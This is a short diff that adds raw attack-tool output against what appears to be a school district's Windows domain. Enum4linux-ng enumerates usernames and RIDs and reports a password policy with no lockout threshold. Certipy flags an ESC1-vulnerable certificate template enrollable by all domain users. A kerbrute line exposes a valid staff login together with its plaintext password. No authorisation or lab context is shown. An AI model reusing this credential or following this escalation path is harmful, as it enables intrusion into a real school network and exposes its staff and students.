@@ -1,0 +1,12 @@
+enum4linux-ng -A 10.132.1.9
+user:[jbrannigan] rid:[0x458]
+user:[mstandish] rid:[0x45a]
+user:[bus.dispatch] rid:[0x461]
+Password policy: minimum length 8, lockout threshold 0
+[*] Certipy v4.8.2
+CA Name             : TAMSWORTH-DC03-CA
+DNS Name            : TUSD-DC03.tamsworth.k12.wy.us
+Template Name       : TamsworthStaffWiFi
+ESC1: 'TAMSWORTH\Domain Users' can enroll
+Certificate Serial Number : 4B00000012E7A9C3D5F1B2A68E000000000012
+kerbrute: [+] VALID LOGIN: mstandish@tamsworth.k12.wy.us:Mustangs2026
